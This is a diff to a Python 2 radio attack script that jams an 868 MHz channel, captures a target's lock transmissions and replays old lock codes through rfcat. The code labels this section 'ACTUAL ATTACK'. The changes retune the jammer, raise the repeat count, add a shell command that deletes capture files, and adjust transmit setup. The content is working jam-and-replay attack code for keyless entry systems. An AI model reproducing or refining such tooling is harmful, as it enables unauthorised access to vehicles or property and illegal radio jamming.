@@ -18,14 +18,14 @@ from RESOURCES import ascii_art
 
 #CONFIG
 freq = 868.4e6 #Hz
-jam_freq = 868.2e6 #Hz
+jam_freq = 868.23e6 #Hz
 baud_rate = 10700 #Symbols/second
 jam_baud_rate = 2400
 packet_length = 159 #Bits
-repeat = 10
+repeat = 20
 max_samples = 1000000
 debug = True
-super_debug = True #Lots of ugly output
+super_debug = False #Lots of ugly output
 file_size_tresh = 135e3
 preamble = "010101010101010101011111111100000"
 preamble2 = "11111111100000"
@@ -194,6 +194,7 @@ def start():
     raw_input("\n[!] [enter] to begin")
     jam()
     #ACTUAL ATTACK:
+    os.system("rm file*")
     while True:
         final_data = filter_data()
         command = str((final_data.split(final_data[:37])[1])[:5])
@@ -220,6 +221,7 @@ def start():
         if command == lock_command:
             print "[!] Target attempting lock"
             stop_jam()
+            time.sleep(0.5)
             rfcat_setup()
             hex = gethex(lock_code)
             print "[!] Transmitting old lock code"
@@ -239,6 +241,7 @@ def start():
         print "[*] Hex : "
         print hex + "\n"
     first_iter = True
+    rfcat_setup()
     while True:
         raw_input("[~] Enter to TX")
         if first_iter == True:
